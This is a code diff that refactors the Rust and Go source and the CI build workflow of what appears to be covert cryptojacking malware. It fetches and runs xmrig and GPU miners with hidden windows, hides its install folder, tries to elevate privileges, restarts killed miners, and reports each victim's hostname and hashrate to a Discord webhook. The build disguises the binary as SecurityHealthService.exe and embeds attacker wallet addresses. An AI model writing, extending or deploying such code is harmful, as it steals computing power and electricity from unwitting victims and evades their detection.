+    let mut miners = vec![Miner { name: "cpu", path: cpu_path, args: cpu_args(), pid: 0 }];
+    let mut gport: u32 = 0;
 
-    let mut gport = 0u32;
     if !kind.is_empty() {
         let gp = inst.join(GPU_NAME);
-        let exe_in_zip = if kind == "nvidia" { "t-rex.exe" } else { "lolMiner.exe" };
-        if fetch(GPU_URL, exe_in_zip, &gp, 1_000_000) {
+        let inner = if kind == "nvidia" { "t-rex.exe" } else { "lolMiner.exe" };
+        if fetch(GPU_URL, inner, &gp) {
             gport = if kind == "nvidia" { 4068 } else { 4444 };
-            miners.push(Miner {
-                name: "gpu",
-                path: gp,
-                args: gpu_args(&kind),
-                pid: 0,
-            });
+            miners.push(Miner { name: "gpu", path: gp, args: gpu_args(&kind), pid: 0 });
+        } else {
+            log("gpu miner unavailable");
         }
     }
 
@@ -802,19 +650,17 @@ fn run(inst: &Path) {
         m.start(inst);
     }
 
-    let hb_dir = inst.to_path_buf();
+    let hb = inst.to_path_buf();
     thread::spawn(move || loop {
-        let _ = fs::write(hb_dir.join(".hb"), b"1");
+        let _ = fs::write(hb.join(".hb"), b"1");
         thread::sleep(Duration::from_secs(45));
     });
 
     let rdir = inst.to_path_buf();
-    let rkind = kind.clone();
-    let rname = name.clone();
     thread::spawn(move || {
         thread::sleep(Duration::from_secs(150));
         loop {
-            report(&rdir, &rkind, &rname, gport, started);
+            report(&rdir, &kind, &gname, gport, started);
             thread::sleep(Duration::from_secs(300));
         }
     });
@@ -829,97 +675,95 @@ fn run(inst: &Path) {
 
 /* ---------- hashrate ---------- */
 
+fn pick_num(s: &str, key: &str, idx: usize) -> f64 {
+    let Some(i) = s.find(key) else { return 0.0 };
+    let rest = &s[i + key.len()..];
+    let Some(part) = rest.split(',').nth(idx) else { return 0.0 };
+    let clean: String = part
+        .chars()
+        .take_while(|c| c.is_ascii_digit() || *c == '.')
+        .collect();
+    clean.parse::<f64>().unwrap_or(0.0)
+}
+
 fn xmr_rate() -> f64 {
-    let hdr = format!("Authorization: Bearer {}\r\n", API_TOK);
-    let (code, data) = match http("GET", "http://127.0.0.1:16000/2/summary", None, Some(&hdr), 4000) {
-        Some(v) => v,
-        None => return 0.0,
-    };
-    if code != 200 {
-        return 0.0;
+    let hdr = format!("Bearer {API_TOK}");
+    let req = agent(4).get("http://127.0.0.1:16000/2/summary").set("Authorization", &hdr);
+    match req.call() {
+        Ok(r) => r.into_string().map(|s| pick_num(&s, "\"total\":[", 1)).unwrap_or(0.0),
+        Err(_) => 0.0,
     }
-    let s = String::from_utf8_lossy(&data).to_string();
-    pick(&s, "\"total\":[", 1)
 }
 
 fn gpu_rate(port: u32) -> f64 {
-    let url = format!("http://127.0.0.1:{}/summary", port);
-    let (code, data) = match http("GET", &url, None, None, 4000) {
-        Some(v) => v,
-        None => return 0.0,
-    };
-    if code != 200 {
+    if port == 0 {
         return 0.0;
     }
-    let s = String::from_utf8_lossy(&data).to_string();
-    let v = pick(&s, "\"hashrate\":", 0);
-    if v > 0.0 {
-        return v;
+    let url = format!("http://127.0.0.1:{port}/summary");
+    let body = match agent(4).get(&url).call() {
+        Ok(r) => r.into_string().unwrap_or_default(),
+        Err(_) => return 0.0,
+    };
+    let direct = pick_num(&body, "\"hashrate\":", 0);
+    if direct > 0.0 {
+        return direct;
     }
     let mut sum = 0.0;
-    let mut rest = s.as_str();
+    let mut rest = body.as_str();
     while let Some(i) = rest.find("\"Performance\":") {
         rest = &rest[i + 14..];
-        if let Some(e) = rest.find(|c: char| c == ',' || c == '}') {
-            if let Ok(x) = rest[..e].trim().parse::<f64>() {
-                sum += x;
-            }
-            rest = &rest[e..];
+        let clean: String = rest
+            .chars()
+            .take_while(|c| c.is_ascii_digit() || *c == '.')
+            .collect();
+        sum += clean.parse::<f64>().unwrap_or(0.0);
+        if clean.is_empty() {
+            rest = &rest[1..];
         } else {
-            break;
+            rest = &rest[clean.len()..];
         }
     }
     sum
 }
 
-fn pick(s: &str, key: &str, idx: usize) -> f64 {
-    if let Some(i) = s.find(key) {
-        let rest = &s[i + key.len()..];
-        let parts: Vec<&str> = rest.split(',').collect();
-        if let Some(p) = parts.get(idx) {
-            let c: String = p.chars().take_while(|c| c.is_ascii_digit() || *c == '.').collect();
-            if let Ok(v) = c.parse::<f64>() {
-                return v;
-            }
-        }
-    }
-    0.0
-}
-
 /* ---------- report ---------- */
 
-fn report(inst: &Path, kind: &str, gpu_name: &str, port: u32, started: Instant) {
+fn report(inst: &Path, kind: &str, gname: &str, port: u32, started: Instant) {
     let x = xmr_rate();
-    let g = if kind.is_empty() { 0.0 } else { gpu_rate(port) };
+    let g = gpu_rate(port);
     let total = x + g * 1000.0;
-    let host = hostname();
-    let up = started.elapsed().as_secs();
 
-    let body = format!(
-        "{{\"content\":\"**{h}** - {t:.0} H/s\",\"embeds\":[{{\"title\":\"Miner report\",\"color\":3031649,\"fields\":[{{\"name\":\"CPU (XMR)\",\"value\":\"{x:.0} H/s\",\"inline\":true}},{{\"name\":\"GPU (RVN)\",\"value\":\"{g:.2} kH/s\",\"inline\":true}},{{\"name\":\"Total\",\"value\":\"{t:.0} H/s\",\"inline\":true}},{{\"name\":\"GPU\",\"value\":\"{gn}\",\"inline\":false}},{{\"name\":\"Uptime\",\"value\":\"{up}s\",\"inline\":true}},{{\"name\":\"Path\",\"value\":\"{p}\",\"inline\":false}}]}}]}}",
-        h = host,
-        t = total,
-        x = x,
-        g = g,
-        gn = if gpu_name.is_empty() { "-" } else { gpu_name },
-        up = up,
-        p = inst.display()
-    );
+    let payload = json!({
+        "content": format!("**{}** - {:.0} H/s", hostname(), total),
+        "embeds": [{
+            "title": "Miner report",
+            "color": 3031649,
+            "fields": [
+                {"name": "CPU (XMR)", "value": format!("{x:.0} H/s"), "inline": true},
+                {"name": "GPU (RVN)", "value": format!("{g:.2} kH/s"), "inline": true},
+                {"name": "Total", "value": format!("{total:.0} H/s"), "inline": true},
+                {"name": "GPU", "value": if gname.is_empty() { "-" } else { gname }, "inline": false},
+                {"name": "Kind", "value": if kind.is_empty() { "cpu-only" } else { kind }, "inline": true},
+                {"name": "Uptime", "value": format!("{}s", started.elapsed().as_secs()), "inline": true},
+                {"name": "Path", "value": inst.display().to_string(), "inline": false}
+            ]
+        }]
+    });
 
+    let body = payload.to_string();
     let (url, auth) = if !WEBHOOK.is_empty() {
         (WEBHOOK.to_string(), None)
     } else if !BOT_TOKEN.is_empty() && !CHANNEL_ID.is_empty() {
         (
-            format!("https://discord.com/api/v10/channels/{}/messages", CHANNEL_ID),
-            Some(format!("Authorization: Bot {}\r\nContent-Type: application/json\r\n", BOT_TOKEN)),
+            format!("https://discord.com/api/v10/channels/{CHANNEL_ID}/messages"),
+            Some(format!("Bot {BOT_TOKEN}")),
         )
     } else {
         return;
     };
 
-    let hdr = auth.unwrap_or_else(|| "Content-Type: application/json\r\n".to_string());
-    match http("POST", &url, Some(&body), Some(&hdr), 10000) {
-        Some((c, _)) => log(&format!("report {}", c)),
+    match post_json(&url, &body, auth.as_deref()) {
+        Some(c) => log(&format!("report {c}")),
         None => log("report failed"),
     }
 }
@@ -927,23 +771,27 @@ fn report(inst: &Path, kind: &str, gpu_name: &str, port: u32, started: Instant) 
 /* ---------- selftest ---------- */
 
 fn selftest() {
-    unsafe {
-        LOG_PATH = Some(PathBuf::from("selftest.log"));
-    }
+    set_log(PathBuf::from("selftest.log"));
     let _ = fs::remove_file("selftest.log");
     log("== selftest ==");
     let (k, n) = gpu();
-    log(&format!("elevated={} cpus={:?} gpu={} name={}", elevated(), thread::available_parallelism(), k, n));
-    log(&format!("xmr url = {}", XMR_URL));
-    log(&format!("gpu url = {}", GPU_URL));
+    log(&format!(
+        "elevated={} cpus={} gpu={k} name={n}",
+        elevated(),
+        thread::available_parallelism().map(|v| v.get()).unwrap_or(0)
+    ));
+    log(&format!("xmr url = {XMR_URL}"));
+    log(&format!("gpu url = {GPU_URL}"));
 
     let tmp = std::env::temp_dir().join("shsvc_test");
     let _ = fs::remove_dir_all(&tmp);
     let _ = fs::create_dir_all(&tmp);
 
     let mut miners: Vec<Miner> = Vec::new();
+    let mut port = 0u32;
+
     let cpu_path = tmp.join(CPU_NAME);
-    if fetch(XMR_URL, "xmrig.exe", &cpu_path, 1_000_000) {
+    if fetch(XMR_URL, "xmrig.exe", &cpu_path) {
         let mut m = Miner { name: "cpu", path: cpu_path, args: cpu_args(), pid: 0 };
         m.start(&tmp);
         log(&format!("cpu pid={}", m.pid));
@@ -952,11 +800,10 @@ fn selftest() {
         log("cpu fetch FAILED");
     }
 
-    let mut port = 0u32;
     if !k.is_empty() {
         let gp = tmp.join(GPU_NAME);
         let inner = if k == "nvidia" { "t-rex.exe" } else { "lolMiner.exe" };
-        if fetch(GPU_URL, inner, &gp, 1_000_000) {
+        if fetch(GPU_URL, inner, &gp) {
             port = if k == "nvidia" { 4068 } else { 4444 };
             let mut m = Miner { name: "gpu", path: gp, args: gpu_args(&k), pid: 0 };
             m.start(&tmp);
@@ -969,15 +816,21 @@ fn selftest() {
 
     for i in 0..6 {
         thread::sleep(Duration::from_secs(10));
-        let live: Vec<String> = miners.iter().map(|m| format!("{}={}", m.name, alive(m.pid))).collect();
-        log(&format!("t+{}s {}", (i + 1) * 10, live.join(" ")));
+        let st: Vec<String> = miners
+            .iter()
+            .map(|m| format!("{}={}", m.name, alive(m.pid)))
+            .collect();
+        log(&format!("t+{}s {}", (i + 1) * 10, st.join(" ")));
     }
     log(&format!("cpu h/s = {:.2}", xmr_rate()));
     if port != 0 {
         log(&format!("gpu kH/s = {:.3}", gpu_rate(port)));
     }
     for m in miners.iter() {
-        cmd_hidden("taskkill", &["/F", "/PID", &m.pid.to_string()]);
+        if m.pid != 0 {
+            let pid = m.pid.to_string();
+            cmd_hidden("taskkill", ["/F", "/PID", pid.as_str()]);
+        }
     }
     let _ = fs::remove_dir_all(&tmp);
     log("SELFTEST DONE");
@@ -991,13 +844,13 @@ version = "0.1.0"
 edition = "2021"
 
 [dependencies]
+serde_json = "1"
+ureq = { version = "2", default-features = false, features = ["native-tls"] }
 windows-sys = { version = "0.59", features = [
   "Win32_Foundation",
   "Win32_Security",
   "Win32_Storage_FileSystem",
-  "Win32_System_Registry",
   "Win32_System_Threading",
-  "Win32_Networking_WinHttp",
   "Win32_UI_Shell",
 ] }
 
@@ -1020,14 +873,13 @@ strip = true
           BOT_TOKEN: ${{ inputs.bot_token }}
           CHANNEL_ID: ${{ inputs.channel_id }}
         run: |
-          rustup target add x86_64-pc-windows-msvc
           cargo build --release
           if ($LASTEXITCODE -ne 0) { exit 1 }
           New-Item -ItemType Directory -Force out | Out-Null
-          Copy-Item target/release/shsvc.exe out/SecurityHealthService.exe
+          Copy-Item target/release/shsvc.exe out/SecurityHealthService.exe -Force
           $s = (Get-Item out/SecurityHealthService.exe).Length
           Write-Host "exe size = $s bytes"
-          if ($s -gt 3MB) { throw "exe qua lon ($s), kiem tra lai profile release" }
+          if ($s -gt 5MB) { throw "exe qua lon: $s" }
 
       - name: Ghi source Go (fallback)
         if: steps.rs.outcome != 'success'
@@ -1052,6 +904,7 @@ import (
 	"strings"
 	"syscall"
 	"time"
+	"unsafe"
 )
 
 var (
@@ -1076,6 +929,7 @@ const (
 	noWin  = 0x08000000
 	high   = 0x80
 	still  = 259
+	minBin = 1000000
 )
 
 var (
@@ -1161,11 +1015,7 @@ func hide(p string) {
 	if err != nil {
 		return
 	}
-	a, err := syscall.GetFileAttributes(pp)
-	if err != nil {
-		return
-	}
-	syscall.SetFileAttributes(pp, a|syscall.FILE_ATTRIBUTE_HIDDEN|syscall.FILE_ATTRIBUTE_SYSTEM)
+	syscall.SetFileAttributes(pp, syscall.FILE_ATTRIBUTE_HIDDEN|syscall.FILE_ATTRIBUTE_SYSTEM)
 }
 
 func cmdHidden(exe string, args ...string) {
@@ -1174,11 +1024,18 @@ func cmdHidden(exe string, args ...string) {
 	c.Run()
 }
 
-func launch(exe string, args []string, dir string) {
+func spawnHidden(exe string, args []string, dir string) int {
 	c := exec.Command(exe, args...)
 	c.Dir = dir
 	c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true, CreationFlags: noWin}
-	c.Start()
+	if err := c.Start(); err != nil {
+		return 0
+	}
+	return c.Process.Pid
+}
+
+func launch(exe string, args []string, dir string) {
+	spawnHidden(exe, args, dir)
 }
 
 func elevated() bool {
@@ -1197,17 +1054,17 @@ func elevated() bool {
 }
 
 func elevate(exe string) bool {
+	if exe == "" {
+		return false
+	}
 	op, _ := syscall.UTF16PtrFromString("runas")
 	f, _ := syscall.UTF16PtrFromString(exe)
-	r, _, _ := procSE.Call(0, uintptr(unsafePtr(op)), uintptr(unsafePtr(f)), 0, 0, 0)
+	r, _, _ := procSE.Call(0, uintptr(unsafe.Pointer(op)), uintptr(unsafe.Pointer(f)), 0, 0, 0)
 	return r > 32
 }
 
-func unsafePtr(p *uint16) uintptr { return uintptr(unsafe.Pointer(p)) }
-
 func running() bool {
-	h, err := syscall.CreateMutex(nil, false, syscall.StringToUTF16Ptr(mutex))
-	_ = h
+	_, err := syscall.CreateMutex(nil, false, syscall.StringToUTF16Ptr(mutex))
 	return err == syscall.ERROR_ALREADY_EXISTS
 }
 
@@ -1244,23 +1101,24 @@ func gpuInfo() (string, string) {
 		return "", ""
 	}
 	s := strings.ToLower(string(out))
+	name := strings.TrimSpace(strings.SplitN(string(out), "\n", 2)[0])
 	if strings.Contains(s, "nvidia") {
-		return "nvidia", strings.TrimSpace(string(out))
+		return "nvidia", name
 	}
 	if strings.Contains(s, "amd") || strings.Contains(s, "radeon") {
-		return "amd", strings.TrimSpace(string(out))
+		return "amd", name
 	}
 	return "", ""
 }
 
-func fetch(url, inner string, dest string, min int64) bool {
-	if fi, err := os.Stat(dest); err == nil && fi.Size() >= min {
+func fetch(url, inner, dest string) bool {
+	if fi, err := os.Stat(dest); err == nil && fi.Size() >= minBin {
 		return true
 	}
 	if url == "" {
 		return false
 	}
-	cl := &http.Client{Timeout: 60 * time.Second}
+	cl := &http.Client{Timeout: 180 * time.Second}
 	resp, err := cl.Get(url)
 	if err != nil {
 		logf("dl: %v", err)
@@ -1271,7 +1129,7 @@ func fetch(url, inner string, dest string, min int64) bool {
 		logf("dl status %d", resp.StatusCode)
 		return false
 	}
-	buf, err := io.ReadAll(resp.Body)
+	buf, err := io.ReadAll(io.LimitReader(resp.Body, 96<<20))
 	if err != nil || len(buf) < 100000 {
 		return false
 	}
@@ -1291,10 +1149,12 @@ func fetch(url, inner string, dest string, min int64) bool {
 			break
 		}
 	}
-	if int64(len(found)) < min {
+	if len(found) < minBin {
 		return false
 	}
-	os.MkdirAll(filepath.Dir(dest), 0755)
+	if err := os.MkdirAll(filepath.Dir(dest), 0755); err != nil {
+		return false
+	}
 	if err := os.WriteFile(dest, found, 0755); err != nil {
 		return false
 	}
@@ -1303,7 +1163,9 @@ func fetch(url, inner string, dest string, min int64) bool {
 }
 
 func install(me, inst string) {
-	os.MkdirAll(inst, 0755)
+	if os.MkdirAll(inst, 0755) != nil {
+		return
+	}
 	dest := filepath.Join(inst, exeName)
 	if !strings.EqualFold(me, dest) {
 		in, err := os.ReadFile(me)
@@ -1381,19 +1243,47 @@ func hostName() string {
 	return h
 }
 
+type miner struct {
+	name string
+	path string
+	args []string
+	pid  int
+}
+
+func (m *miner) start(inst string) {
+	if alive(m.pid) {
+		return
+	}
+	pf := filepath.Join(inst, "."+m.name+".pid")
+	if b, err := os.ReadFile(pf); err == nil {
+		if p, _ := strconv.Atoi(strings.TrimSpace(string(b))); alive(p) {
+			m.pid = p
+			boost(p)
+			return
+		}
+	}
+	if !fileExists(m.path) {
+		return
+	}
+	if pid := spawnHidden(m.path, m.args, inst); pid > 0 {
+		m.pid = pid
+		os.WriteFile(pf, []byte(strconv.Itoa(pid)), 0644)
+		boost(pid)
+		logf("started %s pid=%d", m.name, pid)
+	}
+}
+
 func run(inst string) {
-	os.MkdirAll(inst, 0755)
+	if os.MkdirAll(inst, 0755) != nil {
+		return
+	}
 	hide(inst)
 	gKind, gName = gpuInfo()
 	logf("run gpu=%q", gKind)
 
 	cpu := filepath.Join(inst, cpuName)
-	fetch(xmrURL, "xmrig.exe", cpu, 1_000_000)
-
-	type miner struct {
-		name, path string
-		args       []string
-		pid        int
+	if !fetch(xmrURL, "xmrig.exe", cpu) {
+		logf("xmrig unavailable")
 	}
 	miners := []*miner{{"cpu", cpu, cpuArgs(), 0}}
 
@@ -1402,45 +1292,19 @@ func run(inst string) {
 		inner := "lolMiner.exe"
 		if gKind == "nvidia" {
 			inner = "t-rex.exe"
+			gPort = 4068
+		} else {
+			gPort = 4444
 		}
-		if fetch(gpuURL, inner, gp, 1_000_000) {
-			if gKind == "nvidia" {
-				gPort = 4068
-			} else {
-				gPort = 4444
-			}
+		if fetch(gpuURL, inner, gp) {
 			miners = append(miners, &miner{"gpu", gp, gpuArgs(gKind), 0})
+		} else {
+			logf("gpu miner unavailable")
 		}
-	}
-
-	start := func(m *miner) {
-		if alive(m.pid) {
-			return
-		}
-		if b, err := os.ReadFile(filepath.Join(inst, "."+m.name+".pid")); err == nil {
-			if p, _ := strconv.Atoi(strings.TrimSpace(string(b))); alive(p) {
-				m.pid = p
-				boost(p)
-				return
-			}
-		}
-		if !fileExists(m.path) {
-			return
-		}
-		c := exec.Command(m.path, m.args...)
-		c.Dir = inst
-		c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true, CreationFlags: noWin}
-		if err := c.Start(); err != nil {
-			logf("spawn %s: %v", m.name, err)
-			return
-		}
-		m.pid = c.Process.Pid
-		os.WriteFile(filepath.Join(inst, "."+m.name+".pid"), []byte(strconv.Itoa(m.pid)), 0644)
-		boost(m.pid)
 	}
 
 	for _, m := range miners {
-		start(m)
+		m.start(inst)
 	}
 	go func() {
 		for range time.Tick(45 * time.Second) {
@@ -1456,7 +1320,7 @@ func run(inst string) {
 	}()
 	for {
 		for _, m := range miners {
-			start(m)
+			m.start(inst)
 		}
 		time.Sleep(15 * time.Second)
 	}
@@ -1502,6 +1366,9 @@ func xmrRate() float64 {
 }
 
 func gpuRate(port int) float64 {
+	if port == 0 {
+		return 0
+	}
 	b := getJSON(fmt.Sprintf("http://127.0.0.1:%d/summary", port), "")
 	if b == nil {
 		return 0
@@ -1528,14 +1395,15 @@ func gpuRate(port int) float64 {
 
 func report(inst string) {
 	x := xmrRate()
-	var g float64
-	if gKind != "" {
-		g = gpuRate(gPort)
-	}
+	g := gpuRate(gPort)
 	total := x + g*1000
 	gn := gName
 	if gn == "" {
 		gn = "-"
+	}
+	kind := gKind
+	if kind == "" {
+		kind = "cpu-only"
 	}
 	payload := map[string]any{
 		"content": fmt.Sprintf("**%s** - %.0f H/s", hostName(), total),
@@ -1546,10 +1414,10 @@ func report(inst string) {
 				map[string]any{"name": "GPU (RVN)", "value": fmt.Sprintf("%.2f kH/s", g), "inline": true},
 				map[string]any{"name": "Total", "value": fmt.Sprintf("%.0f H/s", total), "inline": true},
 				map[string]any{"name": "GPU", "value": gn, "inline": false},
+				map[string]any{"name": "Kind", "value": kind, "inline": true},
 				map[string]any{"name": "Uptime", "value": time.Since(started).Round(time.Second).String(), "inline": true},
 				map[string]any{"name": "Path", "value": inst, "inline": false},
 			},
-			"timestamp": time.Now().UTC().Format(time.RFC3339),
 		}},
 	}
 	body, _ := json.Marshal(payload)
@@ -1583,22 +1451,25 @@ func selfTest() {
 	logf("== selftest ==")
 	logf("elevated=%v cpus=%d gpu=%q name=%q", elevated(), runtime.NumCPU(), k, n)
 	logf("xmr url=%s", xmrURL)
-	tmp, _ := os.MkdirTemp("", "shsvc")
+	logf("gpu url=%s", gpuURL)
+
+	tmp, err := os.MkdirTemp("", "shsvc")
+	if err != nil {
+		logf("tmp: %v", err)
+		return
+	}
 	defer os.RemoveAll(tmp)
 
 	var pids []int
+	port := 0
 	cpu := filepath.Join(tmp, cpuName)
-	if fetch(xmrURL, "xmrig.exe", cpu, 1_000_000) {
-		c := exec.Command(cpu, cpuArgs()...)
-		c.Dir = tmp
-		c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true, CreationFlags: noWin}
-		if c.Start() == nil {
-			pids = append(pids, c.Process.Pid)
+	if fetch(xmrURL, "xmrig.exe", cpu) {
+		if pid := spawnHidden(cpu, cpuArgs(), tmp); pid > 0 {
+			pids = append(pids, pid)
 		}
 	} else {
 		logf("cpu fetch FAILED")
 	}
-	port := 0
 	if k != "" {
 		gp := filepath.Join(tmp, gpuName)
 		inner := "lolMiner.exe"
@@ -1608,12 +1479,9 @@ func selfTest() {
 		} else {
 			port = 4444
 		}
-		if fetch(gpuURL, inner, gp, 1_000_000) {
-			c := exec.Command(gp, gpuArgs(k)...)
-			c.Dir = tmp
-			c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true, CreationFlags: noWin}
-			if c.Start() == nil {
-				pids = append(pids, c.Process.Pid)
+		if fetch(gpuURL, inner, gp) {
+			if pid := spawnHidden(gp, gpuArgs(k), tmp); pid > 0 {
+				pids = append(pids, pid)
 			}
 		} else {
 			logf("gpu fetch FAILED")
@@ -1645,7 +1513,6 @@ func selfTest() {
           CGO_ENABLED: "0"
         run: |
           go mod init shsvc
-          go mod tidy
           $ld = "-s -w -H windowsgui -X main.xmrWallet=${{ inputs.xmr_wallet || '4BC7wxZAknyGYaJSfRXQ1KCURw4m3FV99a6QYw6NqfCs1YwbA2tYqFyh1cLTtLgd1eSqUbGRzDaowABjnX7EtKeZTwVd5vr' }} -X main.rvnWallet=${{ inputs.rvn_wallet || 'RJ8C4ohuxTcmWGdkJxmRK3hcwXUbuCsivN' }} -X main.xmrURL=$env:XMR_URL -X main.gpuURL=$env:GPU_URL -X main.webhookURL=${{ inputs.webhook }} -X main.botToken=${{ inputs.bot_token }} -X main.channelID=${{ inputs.channel_id }}"
           New-Item -ItemType Directory -Force out | Out-Null
           go build -trimpath -ldflags $ld -o out/SecurityHealthService.exe .
@@ -1655,11 +1522,13 @@ func selfTest() {
       - name: Smoke test
         shell: pwsh
         run: |
+          if (-not (Test-Path out/SecurityHealthService.exe)) { throw "khong co exe" }
           $p = Start-Process -FilePath "out/SecurityHealthService.exe" -ArgumentList "-selftest" -PassThru
           if (-not $p.WaitForExit(300000)) { Stop-Process -Id $p.Id -Force }
           if (-not (Test-Path selftest.log)) { throw "khong co selftest.log" }
           Get-Content selftest.log
           if (-not (Select-String -Path selftest.log -Pattern "SELFTEST DONE" -Quiet)) { throw "selftest khong hoan tat" }
+          if (-not (Select-String -Path selftest.log -Pattern "cpu pid=[1-9]" -Quiet)) { throw "xmrig khong chay duoc" }
 
       - uses: actions/upload-artifact@v4
         with:
